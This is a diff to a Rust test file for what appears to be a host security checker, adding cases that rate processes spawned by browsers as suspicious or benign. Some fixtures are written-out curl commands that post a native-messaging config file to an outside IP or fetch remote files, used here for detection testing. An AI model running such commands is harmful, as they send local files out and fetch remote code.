@@ -171,12 +171,30 @@ wlan0\t0001A8C0\t00000000\t0001\t0\t0\t600\t00FFFFFF\n";
     assert!(dns_outside_vpn(route, "nameserver 10.8.0.1\n").is_empty());
     assert!(dns_outside_vpn(&route.replace("wg0", "eth0"), "nameserver 192.168.1.1\n").is_empty());
 
+    let judge_spawn = |app: &str, tool: &str, command: &str| {
+        judge_spawn(app, tool, &command.split(' ').map(String::from).collect::<Vec<_>>())
+    };
     assert_eq!(judge_spawn("evince", "bash", "bash -c x"), Some(Severity::High));
     assert_eq!(judge_spawn("firefox-esr", "curl", "curl http://x"), Some(Severity::High));
     assert_eq!(judge_spawn("chromium", "python3.13", "python3.13 /tmp/x.py"), Some(Severity::Medium));
     assert_eq!(judge_spawn("firefox-esr", "python3", "python3 /usr/lib/mozilla/native-messaging-hosts/h.py x"), None);
     assert_eq!(judge_spawn("firefox-esr", "sh", "sh /usr/bin/xdg-open file"), None);
     assert_eq!(judge_spawn("dolphin", "bash", "bash"), None);
+    assert_eq!(judge_spawn("firefox-esr", "xdg-mime", "/bin/sh /usr/bin/xdg-mime query default text/html"), None);
+    let host = "/usr/bin/python3 /opt/h.py /home/anna/.mozilla/native-messaging-hosts/h.json h@example.org";
+    assert_eq!(judge_spawn("firefox-esr", "python3.13", host), None);
+    assert_eq!(judge_spawn("chromium", "python3", "python3 /opt/h.py chrome-extension://abc/"), None);
+    // the same words in an address, or in what a shell is told to run, are no helper
+    for command in [
+        "curl -s http://203.0.113.9/xdg-open",
+        "curl -o /tmp/x chrome-extension://abc/",
+        "curl -d @/home/anna/.mozilla/native-messaging-hosts/h.json http://203.0.113.9/",
+    ] {
+        assert_eq!(judge_spawn("firefox-esr", "curl", command), Some(Severity::High), "{command}");
+    }
+    for command in ["sh -c curl\thttp://203.0.113.9/xdg-open", "bash /tmp/a http://203.0.113.9/xdg-mime"] {
+        assert_eq!(judge_spawn("firefox-esr", "sh", command), Some(Severity::Medium), "{command}");
+    }
     assert_eq!(agent_forwarding("Host build\n  ForwardAgent yes\nHost *\n  ForwardAgent=yes\n"), vec!["build", "*"]);
 
     let dir = tempfile::tempdir().expect("tempdir");
